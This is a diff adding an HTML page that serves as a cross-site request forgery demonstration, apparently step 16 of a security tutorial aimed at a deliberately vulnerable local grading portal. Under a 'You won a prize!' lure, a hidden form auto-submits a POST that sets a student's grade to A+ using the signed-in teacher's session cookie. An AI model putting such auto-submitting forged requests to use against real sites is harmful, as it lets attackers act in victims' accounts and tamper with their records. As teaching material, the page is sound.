@@ -1,0 +1,16 @@
+<!doctype html>
+<!-- Part 3, step 16. Lina serves this on http://127.0.0.1:8000.
+     dr_haddad, signed in to the portal, opens it and his browser POSTs the
+     grade with NO click. The browser attaches his session cookie; the
+     VULNERABLE portal accepts it because nothing proves the request came from
+     one of its own pages (no CSRF token). -->
+<html>
+<head><meta charset="utf-8"><title>You won a prize!</title></head>
+<body>
+  <h1>Loading your prize…</h1>
+  <form id="f" action="http://127.0.0.1:5002/submissions/2/grade" method="POST">
+    <input type="hidden" name="grade" value="A+">
+  </form>
+  <script>document.getElementById("f").submit();</script>
+</body>
+</html>
